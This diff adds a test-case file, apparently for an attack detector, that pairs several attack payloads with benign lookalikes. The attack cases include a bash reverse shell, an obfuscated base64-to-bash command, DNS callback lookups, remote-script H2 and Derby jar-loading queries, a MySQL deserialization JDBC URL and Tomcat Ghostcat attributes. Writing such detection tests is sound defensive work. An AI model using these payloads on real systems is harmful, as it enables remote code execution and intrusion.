@@ -1,0 +1,86 @@
+# Texts that only attackers write. They are stopped when nobody can say where they came from, and also outside a request.
+
+[[case]]
+name = "shell-for-another-machine"
+kind = "attack"
+op = "process.exec"
+args = { argv = ["/nonexistent/sh", "-c", "bash -i >& /dev/tcp/203.0.113.80/9 0>&1"] }
+control = { outside_request = "log" }
+
+[[case]]
+name = "command-that-is-put-together-from-pieces"
+kind = "attack"
+op = "process.exec"
+args = { argv = ["/nonexistent/bash", "-c", "{echo,aWQ=}|{base64,-d}|{bash,-i}"], api = "Runtime.exec" }
+request = { params = { id = "7" } }
+
+[[case]]
+name = "look-up-of-a-name-that-tells-an-attacker"
+kind = "attack"
+op = "process.exec"
+args = { argv = ["/nonexistent/nslookup", "abc123.dnslog.cn"] }
+
+[[case]]
+name = "page-of-a-server-that-tells-an-attacker"
+kind = "attack"
+op = "net.open"
+args = { url = "http://abc123.oast.fun/" }
+request = { params = { id = "7" } }
+
+[[case]]
+name = "database-address-with-a-script-from-another-machine"
+kind = "attack"
+op = "h2.execute"
+args = { text = "jdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'http://127.0.0.1:{port}/init.sql'" }
+
+[[case]]
+name = "database-address-that-rebuilds-what-a-server-sends"
+kind = "attack"
+op = "jdbc.connect"
+args = { url = "jdbc:mysql://203.0.113.80:3306/test?autoDeserialize=true&queryInterceptors=com.mysql.cj.jdbc.interceptors.ServerStatusDiffInterceptor" }
+request = { params = { id = "7" } }
+
+[[case]]
+name = "query-that-loads-code-from-another-machine"
+kind = "attack"
+op = "sql.execute"
+args = { sql = "CALL SQLJ.INSTALL_JAR('http://203.0.113.80/x.jar', 'APP.EXPLOIT', 0)" }
+
+[[case]]
+name = "query-that-runs-a-script-from-another-machine"
+kind = "attack"
+op = "h2.execute"
+args = { text = "RUNSCRIPT FROM 'http://127.0.0.1:{port}/init.sql'" }
+
+[[case]]
+name = "request-that-says-the-server-is-including-a-page"
+kind = "attack"
+# Tomcat, CVE-2020-1938: the attributes come over AJP
+[case.request]
+uri = "/asdf"
+attributes = { "javax.servlet.include.request_uri" = "/", "javax.servlet.include.path_info" = "WEB-INF/web.xml", "javax.servlet.include.servlet_path" = "/" }
+
+[[case]]
+name = "benign-check-whether-a-port-answers"
+kind = "benign"
+op = "process.exec"
+args = { argv = ["bash", "-c", "(echo > /dev/tcp/127.0.0.1/{port}) && echo -i"] }
+
+[[case]]
+name = "benign-name-that-only-ends-like-that-of-an-attacker"
+kind = "benign"
+op = "net.open"
+args = { url = "http://my-dnslog.cn/weekly" }
+request = { params = { id = "7" } }
+
+[[case]]
+name = "benign-database-with-a-script-of-the-program"
+kind = "benign"
+op = "h2.execute"
+args = { text = "jdbc:h2:mem:reports;INIT=CREATE TABLE IF NOT EXISTS reports (id INT)" }
+
+[[case]]
+name = "benign-upkeep-of-a-database"
+kind = "benign"
+op = "sql.execute"
+args = { sql = "CALL SYSCS_UTIL.SYSCS_COMPRESS_TABLE('APP', 'REPORTS', 0)" }
